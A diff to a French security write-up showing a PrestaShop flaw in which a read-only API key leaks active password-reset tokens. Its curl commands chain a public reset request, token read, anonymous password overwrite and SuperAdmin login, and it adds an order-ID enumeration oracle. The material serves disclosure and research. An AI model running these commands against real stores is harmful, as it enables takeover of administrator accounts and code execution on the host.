@@ -203,17 +203,20 @@ Trois choses sont déjà faites, là, depuis un seul `GET`. Le hash bcrypt est d
 **Étape 2. Déclenchez la réinitialisation vous-même.** Pas de clé d'API ici, pas de session, juste le formulaire public. Il faut un token CSRF, alors récupérez la page de login d'abord et réutilisez son token et son cookie jar.
 
 ```bash
-curl -c jar -s "$SHOP/$ADMIN/" -o login.html
+curl -c jar -s "$SHOP/$ADMIN/login" -o login.html
 TOKEN=$(grep -o 'name="request_password_reset\[_token\]" value="[^"]*"' login.html | cut -d'"' -f4)
 
 curl -b jar -c jar -s -o /dev/null -w '%{http_code}\n' \
   -X POST "$SHOP/$ADMIN/request-password-reset" \
-  -d "request_password_reset[email_forgot]=admin@lab.local" \
-  -d "request_password_reset[_token]=$TOKEN" \
-  -d "request_password_reset[buttons][submit_login]="
+  --data-urlencode "request_password_reset[email_forgot]=admin@lab.local" \
+  --data-urlencode "request_password_reset[_token]=$TOKEN" \
+  --data-urlencode "request_password_reset[buttons][submit_login]="
 ```
 
-Attendu : `200`. La boutique a maintenant un token actif posé dans la base de données, et elle a gentiment envoyé ce token par mail au véritable administrateur. L'attaquant n'a jamais besoin de cet email, cependant, ce qui est tout l'intérêt de l'étape suivante.
+Attendu : `302`. La boutique a maintenant un token actif posé dans la base de données, et elle a gentiment envoyé ce token par mail au véritable administrateur. L'attaquant n'a jamais besoin de cet email, cependant, ce qui est tout l'intérêt de l'étape suivante.
+
+![requête de reset acceptée, HTTP 302](/assets/img/prestashop_ro_api_key/04-reset-trigger.png)
+*Déclenchement du reset via le formulaire public, sans clé ni session — HTTP 302, et le token est maintenant actif en base.*
 
 **Étape 3. Lire le token actif via la clé en lecture seule.**
 
@@ -230,8 +233,11 @@ Attendu :
 
 Et le voilà. C'est toute la faille en une seule réponse. Une clé `GET` only vient de lire une credential qui autorise une écriture de mot de passe sur un autre principal. Le champ qui était vide à l'étape 1 contient maintenant un token actif que je peux utiliser.
 
-![token de réinitialisation actif lu via une clé en lecture seule](/assets/img/prestashop_ro_api_key/04-reset-token-read.png)
-*Avant et après. À gauche : le champ du token vide. À droite : le même champ contenant le token actif de 40 caractères, relu via la clé en lecture seule.*
+![reset_password_token vide avant toute réinitialisation](/assets/img/prestashop_ro_api_key/04-token-empty.png)
+*Avant : `GET /api/employees/1` via la clé en lecture seule, le champ du token vide.*
+
+![token de réinitialisation actif lu via une clé en lecture seule](/assets/img/prestashop_ro_api_key/04-token-read.png)
+*Après la requête : le même champ contient maintenant le token actif de 40 caractères, relu directement via la clé en lecture seule.*
 
 **Étape 4. Le formulaire de réinitialisation répond à un demandeur anonyme.**
 
@@ -241,6 +247,9 @@ curl -s -o /dev/null -w '%{http_code} %{size_download}\n' \
 ```
 
 Attendu : `200 13863`. C'est un formulaire de mot de passe, servi sans aucune session.
+
+![URL de réinitialisation construite à partir du token fuité](/assets/img/prestashop_ro_api_key/05-reset-url.png)
+*L'URL de réinitialisation assemblée à partir du token lu via la clé d'API.*
 
 ![formulaire de réinitialisation servi anonymement](/assets/img/prestashop_ro_api_key/05-reset-form.png)
 *Le formulaire de réinitialisation de mot de passe dans une fenêtre privée, token dans la barre d'adresse, aucun mur de login devant.*
@@ -267,7 +276,10 @@ grep -c -E 'Dashboard|Catalog|Customers|Modules|Advanced Parameters' bo.html
 
 Attendu : `200` sur la réinitialisation, puis `200 158471` sur le login, puis `5` entrées de menu matchées. Cette session est SuperAdmin.
 
-![tableau de bord du back office](/assets/img/prestashop_ro_api_key/06-backoffice.png)
+![mot de passe changé avec succès](/assets/img/prestashop_ro_api_key/06-reset-success.png)
+*Le formulaire confirme que le mot de passe a été changé, toujours sans aucune authentification.*
+
+![tableau de bord du back office](/assets/img/prestashop_ro_api_key/06-dashboard.png)
 *Le tableau de bord du back office, connecté avec le mot de passe choisi par l'attaquant. Menu de gauche complet, Modules et Paramètres avancés compris.*
 
 Depuis une session SuperAdmin, installer un module est un chemin supporté vers l'exécution de code sur l'hôte, donc ça ne s'arrête pas au panneau d'admin. Et le propriétaire légitime se retrouve maintenant locked out du compte dont le mot de passe vient d'être réécrit.
@@ -430,6 +442,9 @@ done
 ```
 
 Attendu : `application/pdf` pour la commande 8, `text/html` pour 1 à 7. Ce différentiel vous dit exactement quelles commandes appartiennent au porteur de la clé, ce qui est un joli petit oracle en plus de tout le reste.
+
+![oracle d'énumération sur les ids de commande](/assets/img/prestashop_ro_api_key/09-oracle.png)
+*Rejeu d'une clé sur les ids de commande : `application/pdf` seulement pour la commande que la clé possède, `text/html` pour le reste.*
 
 **Étape 5. Écrivez un mot de passe sur un compte invité.**
 
